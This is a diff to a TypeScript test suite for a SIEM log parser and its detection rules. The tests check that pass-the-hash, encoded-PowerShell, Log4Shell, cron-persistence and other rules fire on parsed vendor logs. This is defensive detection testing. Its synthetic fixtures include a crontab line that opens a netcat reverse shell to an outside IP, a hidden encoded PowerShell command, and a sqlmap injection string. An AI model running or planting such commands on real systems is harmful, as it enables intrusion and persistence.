@@ -4639,7 +4639,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 172;    // may only grow
+  const FIXED_FLOOR = 182;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -6402,6 +6402,191 @@ const covered = new Set<string>();
     rule: { level: 99, description: "some other product" }, agent: { name: "x" } }));
   ok(String(notWz?.source ?? "") !== "wazuh",
     `3cc: a level outside Wazuh's own 0-15 scale is not a Wazuh alert (got ${notWz?.parserUsed})`);
+}
+
+// ── 3cd. Rules that speak the language the parser writes ───────────────────
+// A condition resolves `log.message` and nothing else — never the raw payload,
+// never `fields`. So a rule keyed on a vendor's RAW JSON key names can match a
+// fixture and never match an ingested record, and it looks enabled the whole
+// time. `tools/audit-rule-vocabulary.ts` measures the whole library; this pins
+// the ones fixed here, through the real parser and the real rule text.
+{
+  const byName = new Map<string, any>();
+  for (const r of OUT_OF_BOX_RULES as any[]) byName.set(r.name, r);
+
+  // A pattern_match rule's conditions are ANDed: the record must satisfy every
+  // message regex before the rule fires.
+  const firesOn = (ruleName: string, message: string): boolean | string => {
+    const rule = byName.get(ruleName);
+    if (!rule) return `rule "${ruleName}" is not in the library`;
+    const conds = (rule.conditions ?? []).filter(
+      (c: any) => c?.field === "message" && c?.operator === "regex" && typeof c?.value === "string");
+    if (!conds.length) return `rule "${ruleName}" has no message regex`;
+    for (const c of conds) {
+      let re: RegExp;
+      // The engine's own (?i) prefix convention.
+      const body = c.value.startsWith("(?i)") ? c.value.slice(4) : c.value;
+      const flags = c.value.startsWith("(?i)") ? "i" : "";
+      try { re = new RegExp(body, flags); } catch (e: any) { return `bad regex: ${e?.message}`; }
+      if (!re.test(message)) return false;
+    }
+    return true;
+  };
+  const parsedMessage = (line: string): string => {
+    let r: any; try { r = parseLogLine(line); } catch { return ""; }
+    return String(r?.message ?? "");
+  };
+
+  // Pass-the-hash. The rule matched only the raw Windows JSON keys, and the
+  // logon parser did not surface KeyLength at all — so both halves had to move
+  // before this could fire on anything a SIEM actually stores.
+  const pth = parsedMessage(JSON.stringify({ EventTime: "2026-08-06 14:22:31",
+    Hostname: "WKS-FIN-014.contoso.local", EventID: 4625, Channel: "Security",
+    TargetUserName: "dana.whitfield", TargetDomainName: "CONTOSO", LogonType: 3,
+    AuthenticationPackageName: "NTLM", KeyLength: 0, IpAddress: "10.44.12.61",
+    Status: "0xc000006d", SubStatus: "0xc0000064", WorkstationName: "KALI" }));
+  ok(/keyLength=0/.test(pth) && /auth=NTLM/.test(pth),
+    `3cd: the logon parser states the key length (got ${pth})`);
+  ok(firesOn("Pass-the-Hash - NTLM Network Logon with Zero Key Length", pth) === true,
+    `3cd: …and the pass-the-hash rule fires on it`);
+  // An ordinary NTLM logon that negotiated a real key must NOT fire.
+  const pthOk = parsedMessage(JSON.stringify({ EventTime: "2026-08-06 14:23:00",
+    Hostname: "WKS-FIN-015", EventID: 4624, Channel: "Security",
+    TargetUserName: "dana.whitfield", TargetDomainName: "CONTOSO", LogonType: 3,
+    AuthenticationPackageName: "NTLM", KeyLength: 128, IpAddress: "10.44.12.62" }));
+  ok(firesOn("Pass-the-Hash - NTLM Network Logon with Zero Key Length", pthOk) === false,
+    `3cd: a negotiated key length is not a pass-the-hash (got ${pthOk})`);
+
+  // Sysmon Event 1 never put the COMMAND LINE in the message, so every
+  // detection written against what was actually run was dark on the highest
+  // volume process-execution source there is.
+  const sysmon = parsedMessage(JSON.stringify({ EventTime: "2026-08-09 14:22:31",
+    Hostname: "FIN-WS-2214", Channel: "Microsoft-Windows-Sysmon/Operational", EventID: 1,
+    Image: "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    CommandLine: "powershell.exe -nop -w hidden -enc SQBFAFgAKABOAGUAdwAtAE8AYgBqAGUAYwB0ACAA",
+    User: "CORP\\amcguire", ParentImage: "C:\\Windows\\System32\\cmd.exe" }));
+  ok(/cmd=powershell\.exe -nop -w hidden -enc /.test(sysmon),
+    `3cd: Sysmon states what was run (got ${sysmon})`);
+  ok(firesOn("Encoded PowerShell Execution", sysmon) === true,
+    `3cd: …and the encoded-PowerShell rule fires on it`);
+
+  // Cisco FMC's key-value form leaves the Snort rule name UNQUOTED, and only
+  // the quoted spelling was read — so the one text saying WHAT was detected was
+  // dropped, and the record fell to a bare "Blocked src -> dst policy=".
+  const fmc = parsedMessage("FMC: Priority=1 DeviceUUID=4f2d8a90-1c3b-11ee-9df2-b2a84d4e2a10 EventType=IntrusionEvent Classification=attempted-admin SrcIP=203.0.113.45 DstIP=10.20.4.17 SrcPort=51844 DstPort=443 Protocol=tcp Action=Blocked GID=1 SID=58722 Message=SERVER-WEBAPP Log4j JNDI remote code execution attempt");
+  ok(/Log4j JNDI remote code execution attempt/.test(fmc) && !/policy=\s*$/.test(fmc),
+    `3cd: the signature FMC matched is the record (got ${fmc})`);
+  ok(firesOn("Log4Shell / Log4j Exploit Attempt", fmc) === true,
+    `3cd: …and the Log4Shell rule fires on it`);
+  // The quoted SFIMS spelling still works — the fix added a form, not replaced one.
+  const sfims = parsedMessage('firepower SFIMS: Protocol: TCP, SrcIP: 192.168.1.100, DstIP: 10.0.0.5, SrcPort: 45123, DstPort: 80, GID: 1, SID: 2100498, Message: "GPL ATTACK_RESPONSE id check returned root", InlineResult: Blocked');
+  ok(/GPL ATTACK_RESPONSE id check returned root/.test(sfims),
+    `3cd: the quoted SFIMS form still reads its signature (got ${sfims})`);
+
+  // Three more rules that named raw keys their parser rewrites.
+  const ct = parsedMessage(JSON.stringify({ eventVersion: "1.09", eventTime: "2026-08-20T13:02:00Z",
+    eventSource: "iam.amazonaws.com", eventName: "CreateUser", awsRegion: "us-east-1",
+    sourceIPAddress: "203.0.113.66", userIdentity: { type: "IAMUser", arn: "arn:aws:iam::123456789012:user/admin",
+      accountId: "123456789012", userName: "admin" },
+    requestParameters: { userName: "bob" }, eventID: "9f2b", eventType: "AwsApiCall" }));
+  ok(firesOn("AWS IAM User Created", ct) === true,
+    `3cd: AWS IAM User Created fires on the parsed CloudTrail shape (got ${ct})`);
+
+  const k8s = parsedMessage(JSON.stringify({ kind: "Event", apiVersion: "audit.k8s.io/v1",
+    level: "Metadata", auditID: "9f2b", stage: "ResponseComplete",
+    requestURI: "/api/v1/namespaces/kube-system/secrets", verb: "list",
+    user: { username: "dev-user" }, sourceIPs: ["10.4.9.31"],
+    objectRef: { resource: "secrets", namespace: "kube-system" },
+    responseStatus: { code: 200 }, requestReceivedTimestamp: "2026-08-20T13:04:00.000Z" }));
+  ok(firesOn("Kubernetes Secret Accessed", k8s) === true,
+    `3cd: Kubernetes Secret Accessed fires on the parsed audit shape (got ${k8s})`);
+
+  const waf = parsedMessage(JSON.stringify({ timestamp: 1787064000000, formatVersion: 1,
+    webaclId: "arn:aws:wafv2:us-east-1:123456789012:regional/webacl/prod/9f",
+    terminatingRuleId: "SQLiRule", action: "BLOCK",
+    httpRequest: { clientIp: "203.0.113.7", country: "CN", uri: "/login", httpMethod: "POST",
+      headers: [{ name: "User-Agent", value: "sqlmap/1.7" }], args: "user=admin%27+OR+1%3D1" } }));
+  ok(firesOn("User Agent String Anomaly - Known Malware Tool", waf) === true,
+    `3cd: the user-agent rule reads the parsed 'ua=' spelling (got ${waf})`);
+
+  // And the precision fix: `nc ` had no left boundary, so a HIGH-severity
+  // persistence alert fired on any cron line containing "maintenance ",
+  // "instance ", "sync " or "since ".
+  const benignCron = "Aug 20 03:00:01 host CROND[9421]: (root) CMD (/opt/scripts/maintenance /etc/cron.daily/rotate)";
+  ok(firesOn("Linux Cron Persistence - Crontab Modified", benignCron) === false,
+    `3cd: "maintenance " is not netcat (fired on: ${benignCron})`);
+  const realCron = "Aug 20 03:05:11 host crontab[9422]: (root) REPLACE (root) -- entry: */5 * * * * nc -e /bin/sh 203.0.113.66 4444";
+  ok(firesOn("Linux Cron Persistence - Crontab Modified", realCron) === true,
+    `3cd: a crontab installing a netcat reverse shell still fires`);
+}
+
+// ── 3ce. Four records that named themselves and were not heard ─────────────
+{
+  // ESET writes `threat_name=`, and the capture required `threat` to be
+  // followed immediately by = or : — so the underscore made it miss, and the
+  // message then ASSERTED `threat=none`. That is not an absence but a claim: a
+  // Trojan detection reporting that there was no threat. `level` reads the same
+  // variable, so it filed at info too.
+  const eset: any = parseLogLine('<134>Aug 20 14:22:00 esetsrv ESET: event_type=Threat_Event ipv4=10.4.9.22 hostname=WKS-22 threat_type=Trojan threat_name=Win32/Agent.ABC scanner_id="On-demand scanner" object_uri="C:\\Users\\jrivera\\Downloads\\invoice.exe" action_taken="cleaned by deleting" username="ACME\\jrivera"');
+  ok(!/threat=none/.test(String(eset?.message ?? "")),
+    `3ce: a detection does not report that there was no threat (got ${eset?.message})`);
+  ok(eset?.fields?.threatName === "Win32/Agent.ABC" && eset?.level === "error",
+    `3ce: the threat ESET named, at the level a Trojan deserves (got ${eset?.level} ${eset?.fields?.threatName})`);
+  ok(/C:\\Users\\jrivera\\Downloads\\invoice\.exe/.test(String(eset?.message ?? "")),
+    `3ce: object_uri is where it was found (got ${eset?.message})`);
+  ok(!/\w+=\s(?:\w+=|$)/.test(String(eset?.message ?? "")),
+    `3ce: no empty assignments (got ${eset?.message})`);
+  // An ESET line with no readable action must NOT claim the threat was allowed.
+  const esetQuiet: any = parseLogLine('<134>Aug 20 14:23:00 esetsrv ESET: event_type=FirewallAggregated_Event ipv4=10.4.9.23 hostname=WKS-23 source_uuid=9f2c');
+  ok(esetQuiet?.action !== "allow",
+    `3ce: an anti-malware product does not report "allow" by default (got ${esetQuiet?.action})`);
+
+  // LEEF: `sev` is a NUMBER on its own 1-10 scale, and the fallback message was
+  // the vendor and the event id.
+  const leef: any = parseLogLine("LEEF:2.0|Trend Micro|Deep Security Agent|20.0.0.1|4000000|" +
+    ["cat=Intrusion Prevention", "name=Apache Struts OGNL Injection", "sev=8",
+     "src=203.0.113.7", "dst=10.4.2.20", "dstPort=443", "act=IDS:Reset", "proto=tcp"].join("\t"));
+  ok(/Apache Struts OGNL Injection/.test(String(leef?.message ?? "")),
+    `3ce: the signature LEEF named is the message, not the vendor and an id (got ${leef?.message})`);
+  ok(leef?.level === "error",
+    `3ce: sev=8 on LEEF's own 1-10 banding is high (got ${leef?.level})`);
+  // …and the low end of that scale must stay low, or the banding is decoration.
+  const leefLow: any = parseLogLine("LEEF:2.0|Trend Micro|Deep Security Agent|20.0.0.1|4000001|" +
+    ["cat=System", "name=Agent heartbeat", "sev=2", "src=10.4.2.20"].join("\t"));
+  ok(leefLow?.level === "info",
+    `3ce: sev=2 is not an alert (got ${leefLow?.level})`);
+  // A LEEF record that DOES carry msg= keeps its original message shape.
+  const leefMsg: any = parseLogLine("LEEF:2.0|IBM|QRadar|1.0|9001|" +
+    ["msg=Authentication failed", "sev=5", "src=10.1.1.5"].join("\t"));
+  ok(/Authentication failed/.test(String(leefMsg?.message ?? "")),
+    `3ce: msg= still wins when present (got ${leefMsg?.message})`);
+
+  // vCenter writes its audit trail as a bracketed sequence and none of it was
+  // read: `message` was the raw line and `user` stayed empty.
+  const vc: any = parseLogLine('<166>2026-08-20T14:02:00.114Z vcsa01 vpxd 2261 - -  Event [1234567] [1-1] [2026-08-20T14:02:00.114Z] [vim.event.PermissionAddedEvent] [info] [VSPHERE.LOCAL\\svc-backup] [Datacenter-DC1] [1234567] [Permission created for VSPHERE.LOCAL\\svc-backup on Datacenter-DC1, role Administrator, propagating true]');
+  ok(vc?.user === "VSPHERE.LOCAL\\svc-backup",
+    `3ce: vCenter names the principal who acted (got ${vc?.user})`);
+  ok(vc?.fields?.operation === "PermissionAddedEvent" && vc?.fields?.targetObject === "Datacenter-DC1",
+    `3ce: the event type and the object are columns (got ${JSON.stringify(vc?.fields)})`);
+  ok(vc?.level === "warn" && /role Administrator/.test(String(vc?.message ?? "")),
+    `3ce: granting Administrator on a datacenter is not routine (got ${vc?.level})`);
+  // An ordinary vpxd event stays at info.
+  const vcQuiet: any = parseLogLine('<166>2026-08-20T14:03:00.114Z vcsa01 vpxd 2261 - -  Event [1234568] [1-1] [2026-08-20T14:03:00.114Z] [vim.event.VmPoweredOnEvent] [info] [VSPHERE.LOCAL\\ops] [prod-web-01] [1234568] [prod-web-01 on host esx-04 in DC1 is powered on]');
+  ok(vcQuiet?.level === "info" && vcQuiet?.user === "VSPHERE.LOCAL\\ops",
+    `3ce: powering on a VM is not a permission change (got ${vcQuiet?.level})`);
+
+  // kafka.authorizer.logger writes one fixed sentence and nothing spoke it —
+  // no `src=`, no `user=`, no `msg=` for the generic extractors to find.
+  const kf: any = parseLogLine("<134>Aug 20 14:10:00 kafka-1 kafka-authorizer: [2026-08-20 14:10:00,114] INFO Principal = User:svc-etl is Denied Operation = Read from host = 203.0.113.66 on resource = Topic:LITERAL:payments-pii for request = Fetch with resourceRefCount = 1 (kafka.authorizer.logger)");
+  ok(kf?.sourceIp === "203.0.113.66" && kf?.level === "warn",
+    `3ce: a denied read states where it came from (got ${kf?.sourceIp}/${kf?.level})`);
+  ok(kf?.user === "svc-etl",
+    `3ce: the principal is the account, not "User:" plus the account (got ${kf?.user})`);
+  ok(kf?.fields?.outcome === "failure" && kf?.fields?.targetObject === "Topic:LITERAL:payments-pii",
+    `3ce: the topic denied and the outcome are columns (got ${JSON.stringify(kf?.fields)})`);
+  const kfOk: any = parseLogLine("<134>Aug 20 14:11:00 kafka-1 kafka-authorizer: [2026-08-20 14:11:00,114] DEBUG Principal = User:svc-etl is Allowed Operation = Read from host = 10.4.2.9 on resource = Topic:LITERAL:events for request = Fetch with resourceRefCount = 1 (kafka.authorizer.logger)");
+  ok(kfOk?.fields?.outcome === "success" && kfOk?.level !== "warn",
+    `3ce: an allowed read is not a denial (got ${kfOk?.level}/${JSON.stringify(kfOk?.fields?.outcome)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
